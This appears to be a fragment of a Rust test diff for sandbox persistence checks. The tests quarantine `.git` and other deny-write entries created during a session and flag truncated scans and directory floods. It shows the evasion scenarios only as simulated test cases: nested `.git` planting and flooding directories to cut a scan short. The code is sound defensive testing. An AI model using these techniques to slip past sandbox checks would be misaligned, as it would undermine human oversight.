+        assert!(fs::symlink_metadata(ws.join("hidden/.git")).is_err());
+        assert!(fs::symlink_metadata(ws.join("rosub/.git")).is_err());
+
+        let _ = fs::set_permissions(&ws, fs::Permissions::from_mode(0o700));
         let _ = fs::remove_dir_all(&ws);
     }
 
@@ -674,13 +1007,12 @@ mod tests {
         fs::create_dir_all(ws.join("a/.git")).unwrap();
         fs::create_dir_all(ws.join("b/c/d/.git")).unwrap();
 
-        // 1. Simulate truncated pre-scan (`pre_scan_truncated = true`): existing `b/c/d/.git`
-        //    must NEVER be renamed—only surfaced in `unverified_git_notices`.
         let truncated_snap = PersistenceSnapshot {
             workspace_canon: fs::canonicalize(&ws).unwrap(),
             before: BTreeMap::new(),
             missing_deny_write: Vec::new(),
             existing_git_entries: BTreeSet::new(),
+            pre_unreadable_dirs: BTreeSet::new(),
             pre_scan_truncated: true,
         };
         let r1 = truncated_snap.quarantine_created_deny_write("al_sess_trunc");
@@ -688,13 +1020,12 @@ mod tests {
         assert!(!r1.unverified_git_notices.is_empty());
         assert!(ws.join("b/c/d/.git").is_dir());
 
-        // 2. Simulate clean pre-scan followed by post-scan directory flood (`max_scan_dirs = 2`):
-        //    `post_scan_flood_detected` MUST be true!
         let clean_snap = PersistenceSnapshot {
             workspace_canon: fs::canonicalize(&ws).unwrap(),
             before: BTreeMap::new(),
             missing_deny_write: Vec::new(),
             existing_git_entries: BTreeSet::new(),
+            pre_unreadable_dirs: BTreeSet::new(),
             pre_scan_truncated: false,
         };
         let r2 = clean_snap.quarantine_created_deny_write_with_limit("al_sess_flood", 2);
